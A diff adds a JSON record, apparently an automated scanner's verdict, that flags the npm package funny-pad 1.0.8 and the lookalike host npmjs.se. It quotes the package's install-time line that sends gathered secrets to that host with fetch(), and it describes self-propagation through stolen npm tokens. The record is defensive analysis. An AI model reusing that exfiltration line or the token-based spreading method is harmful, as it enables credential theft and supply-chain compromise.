@@ -1,0 +1,23 @@
+{
+ "host": "npmjs.se",
+ "verdict": "suspicious",
+ "why_not": "",
+ "evidence": {
+  "file": "node_modules/funny-pad/bundle.js",
+  "line": 112,
+  "text": "fetch(\"https://npmjs.se/data?data=\"+JSON.stringify(secrets))",
+  "package": "funny-pad",
+  "version": "1.0.8",
+  "came_in_through": [
+   "funny-pad"
+  ],
+  "about": "package funny-pad 1.0.8, wanted by the project itself; runs at install: postinstall: node bundle.js"
+ },
+ "what_for": "At install, funny-pad scans for secrets with Trufflehog and sends them to this host, whose name imitates npmjs. It also uses any npm tokens found to inject itself into other packages and publish them. Do not allow.",
+ "calls": 1,
+ "cost_usd": 0.0719,
+ "left_out": [
+  "node_modules/@next/swc-linux-x64-gnu/next-swc.linux-x64-gnu.node"
+ ],
+ "binary": []
+}
